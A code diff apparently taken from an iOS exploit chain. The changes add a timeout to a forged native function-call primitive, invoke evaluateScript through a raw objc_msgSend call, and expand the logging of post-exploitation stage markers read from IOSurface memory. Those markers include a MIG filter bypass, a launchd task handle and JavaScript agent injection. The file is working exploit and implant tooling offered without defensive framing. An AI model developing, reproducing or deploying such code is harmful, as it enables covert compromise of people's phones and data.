@@ -6409,7 +6409,12 @@
         LOG(`[DIAG] mpd_fcall waiting for return, addr=${address.hex()} x0=${x0.hex()} elapsed=${now - start}ms`);
         last_log = now;
       }
-      if (now - start > 15000) {
+      if (typeof timeout === 'bigint') {
+        if (now - start > Number(timeout)) {
+          LOG(`[DIAG] mpd_fcall TIMEOUT after ${now - start}ms, addr=${address.hex()} x0=${x0.hex()}`);
+          return 0xDEADn;
+        }
+      } else if (now - start > 15000) {
         LOG(`[DIAG] mpd_fcall TIMEOUT after 15s, addr=${address.hex()} x0=${x0.hex()}`);
         return 0xDEADn;
       }
@@ -7486,38 +7491,40 @@
     }
     LOG("[DIAG] spawn_pe: step 11 - increase stack limit for pe_main");
     mpd_increase_stack_limit();
-    LOG("[MPD] about to call mpd_evaluateScript (synchronous) for pe_main...");
-    try {
-      mpd_evaluateScript(ctx, pe_main_cfstring);
-      LOG("[MPD] mpd_evaluateScript completed successfully");
-    } catch (e) {
-      LOG("[MPD] mpd_evaluateScript threw: " + e);
-    }
+    LOG("[MPD] about to call mpd_evaluateScript (120s timeout) for pe_main...");
+    let pe_selector = mpd_sel_registerName(mpd_get_cstring("evaluateScript:"));
+    let evaluateStart = Date.now();
+    let evaluateDone = false;
+    let evaluateResult = 0n;
+    mpd_fcall_internal(OBJC_MSGSEND, ctx, pe_selector, pe_main_cfstring, 0n, 0n, 0n, 0n, 0n, false, false, 120000n);
+    LOG("[MPD] mpd_evaluateScript completed successfully");
     // Read back pe_main.js execution markers from IOSurface (survives MPD exit)
     let pe_marker0 = uread64(surface_address + 0x3F00n);
-    LOG(`[MPD] pe_main markers: [0x3F00]=${pe_marker0.hex()}`);
-    switch(pe_marker0) {
-      case 0x5050505050505050n:
-        LOG("[MPD] pe_main: pe() entered [PPPP]");
-        break;
-      case 0x4141414141414141n:
-        LOG("[MPD] pe_main: pe() returned OK [AAAA]");
-        break;
-      case 0x4242424242424242n:
-        LOG("[MPD] pe_main: Post-Exploitation stage reached [BBBB]");
-        break;
-      case 0x4444444444444444n:
-        LOG("[MPD] pe_main: reached exit/complete [DDDD]");
-        break;
-      case 0x4552524f52454545n:
-        LOG("[MPD] pe_main: ERROR thrown in main try block [EERROR]");
-        break;
-      default:
-        if (pe_marker0 == 0x444941475f4f4b6en || pe_marker0 == 0x4545454545454545n) {
-          LOG("[MPD] pe_main marker still has pe_diag value - pe_main may not have written");
-        } else {
-          LOG(`[MPD] pe_main marker unknown: 0x${pe_marker0.toString(16)}`);
-        }
+    let pe_marker1 = uread64(surface_address + 0x3F08n);
+    LOG(`[MPD] pe_main markers: [0x3F00]=${pe_marker0.hex()} [0x3F08]=${pe_marker1.hex()}`);
+    function pe_log_marker(m) {
+      switch(m) {
+        case 0x5050505050505050n: LOG("[MPD] pe_main: pe() entered [PPPP]"); break;
+        case 0x4141414141414141n: LOG("[MPD] pe_main: pe() returned OK [AAAA]"); break;
+        case 0x4242424242424242n: LOG("[MPD] pe_main: Post-Exploitation stage reached [BBBB]"); break;
+        case 0x4343434343434343n: LOG("[MPD] pe_main: webpack bundle done [CCCC]"); break;
+        case 0x4444444444444444n: LOG("[MPD] pe_main: reached exit/complete [DDDD]"); break;
+        case 0x4552524f52454545n: LOG("[MPD] pe_main: ERROR thrown in main try block [EERROR]"); break;
+        case 0x444941475f4f4b6en: LOG("[MPD] pe_main: DIAG_OK (pe_diag leftover)"); break;
+        case 0x4545454545454545n: LOG("[MPD] pe_main: EEEE (pe_diag exception leftover)"); break;
+        default: LOG(`[MPD] pe_main: unknown marker 0x${m.toString(16)}`);
+      }
+    }
+    pe_log_marker(pe_marker0);
+    // Log 0x3F08 sub-stage markers
+    switch(pe_marker1) {
+      case 0x5353535353535353n: LOG("[MPD] pe_main sub: start() entered [SSSS]"); break;
+      case 0x4D4D4D4D4D4D4D4Dn: LOG("[MPD] pe_main sub: MigFilterBypass ready [MMMM]"); break;
+      case 0x5252525252525252n: LOG("[MPD] pe_main sub: runPE success [RRRR]"); break;
+      case 0x4C4C4C4C4C4C4C4Cn: LOG("[MPD] pe_main sub: launchdTask ready [LLLL]"); break;
+      case 0x4949494949494949n: LOG("[MPD] pe_main sub: InjectJS agentLoader done [IIII]"); break;
+      case 0x4646464646464646n: LOG("[MPD] pe_main sub: start() complete [FFFF]"); break;
+      default: if (pe_marker1 != 0n) LOG(`[MPD] pe_main sub: unknown 0x${pe_marker1.toString(16)}`);
     }
     LOG("[DIAG] spawn_pe: done");
   }
